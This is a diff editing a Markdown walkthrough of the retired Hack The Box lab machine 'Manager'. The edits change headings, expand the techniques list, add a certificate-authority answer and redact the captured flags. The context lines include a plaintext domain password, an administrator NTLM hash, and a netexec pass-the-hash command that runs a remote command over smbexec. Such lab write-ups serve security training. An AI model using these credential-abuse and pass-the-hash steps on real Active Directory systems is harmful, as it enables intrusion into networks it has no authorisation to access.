@@ -1,4 +1,4 @@
-# MANAGER
+# Manager
 
 [Machine link](https://app.hackthebox.com/machines/Manager)
 
@@ -13,7 +13,7 @@
 | **Release Date** | 2023-10-21                                                    |
 | **Retire Date**  | 2024-04-16                                                    |
 | **IP**           | `10.129.9.199`                                                |
-| **Techniques**   | WinRM (`evil-winrm`), AD CS abuse, DCSync, Pass-the-Hash      |
+| **Techniques**   | RID cycling (`netexec`), User enum (`kerbrute`), Password spraying, MSSQL `xp_dirtree`, Backup extraction, WinRM (`evil-winrm`), AD CS `ESC7` (`Certipy`), Pass-the-Hash |
 | **Tags**         | `#windows` `#activedirectory` `#smb` `#ldap` `#winrm` `#adcs` |
 
 ---
@@ -105,7 +105,7 @@ Service Info: Host: DC01; OS: Windows; CPE: cpe:/o:microsoft:windows
 10.129.9.199 manager.htb dc01.manager.htb
 ```
 
-## Task 1
+### Task 1
 
 **What is the domain name to which Manager is the domain controller?**
 
@@ -116,7 +116,7 @@ SMB         10.129.9.199    445    DC01             [*] Windows 10 / Server 2019
 
 **ans:** `manager.htb`
 
-## Task 2
+### Task 2
 
 **What username has the relative identifier (RID) of 1116 on Manager?**
 
@@ -171,7 +171,7 @@ SMB         10.129.9.199    445    DC01             1119: MANAGER\Operator (SidT
 
 **ans:** `Raven`
 
-## Task 3
+### Task 3
 
 **What user on manager.htb uses their lowercase username as their password?**
 
@@ -260,7 +260,7 @@ SMB         10.129.9.199    445    DC01             [-] manager.htb\administrato
 
 **ans:** `operator`
 
-## Task 4
+### Task 4
 
 **What is the MSSQL procedure that allows for reading files from the file system?**
 
@@ -331,7 +331,7 @@ Windows                         1      0
 
 **ans:** `xp_dirtree`
 
-## Task 5
+### Task 5
 
 **What is the full path to the website backup archive?**
 
@@ -352,7 +352,7 @@ website-backup-27-07-23-old.zip       1      1
 
 **ans:** `C:\inetpub\wwwroot\website-backup-27-07-23-old.zip`
 
-## Task 6
+### Task 6
 
 **What is the raven user's password?**
 
@@ -477,7 +477,7 @@ Archive:  website-backup-27-07-23-old.zip
 
 **ans:** `R4v3nBe5tD3veloP3r!123`
 
-## User Flag
+### Task 7: User Flag
 
 **Submit the flag located on the raven user's desktop.**
 
@@ -505,10 +505,10 @@ Mode                LastWriteTime         Length Name
 
 
 *Evil-WinRM* PS C:\Users\Raven\Desktop> type user.txt
-f8b119b1540ae946eb08d5a7138ff4f3
+f8b1…f4f3
 ```
 
-## Task 8
+### Task 8
 
 **What is the name of the certificate authority on Manager?**
 
@@ -572,13 +572,15 @@ Certificate Authorities
 Certificate Templates                   : [!] Could not find any certificate templates
 ```
 
-## Task 9
+**ans:** `manager-DC01-CA`
+
+### Task 9
 
 **What ESC vulnerability is identified in this CA's configuration having to do with the raven user?**
 
 **ans:** `ESC7`
 
-## Task 10
+### Task 10
 
 **What flag in the certipy ca command gives the Manage Certificates permission to a user?**
 
@@ -591,7 +593,7 @@ manager options:
 
 **ans:** `-add-officer`
 
-## Task 11
+### Task 11
 
 **What is the administrator user's NTLM hash?**
 
@@ -670,12 +672,12 @@ Would you like to save the private key? (y/N): y
 - Deleting `<ID>.key` makes `-retrieve` save only a PEM (`administrator.crt`) with no usable PFX — start a fresh request to regenerate the key pair.
 - Restore real time afterwards with `sudo timedatectl set-ntp true`.
 
-### Root flag
+### Root Flag
 
 ```bash
 ❯ nxc smb 10.129.9.199 -u Administrator -H 'ae5064c2f62317332c88629e025924ef' \
     -x 'type C:\Users\Administrator\Desktop\root.txt' --exec-method smbexec
 SMB  10.129.9.199  445  DC01  [+] manager.htb\Administrator:ae5064c2f62317332c88629e025924ef (Pwn3d!)
 SMB  10.129.9.199  445  DC01  [+] Executed command via smbexec
-SMB  10.129.9.199  445  DC01  4cfe20e3aab249bca5c7fd27aa6bf816
+SMB  10.129.9.199  445  DC01  4cfe…f816
 ```
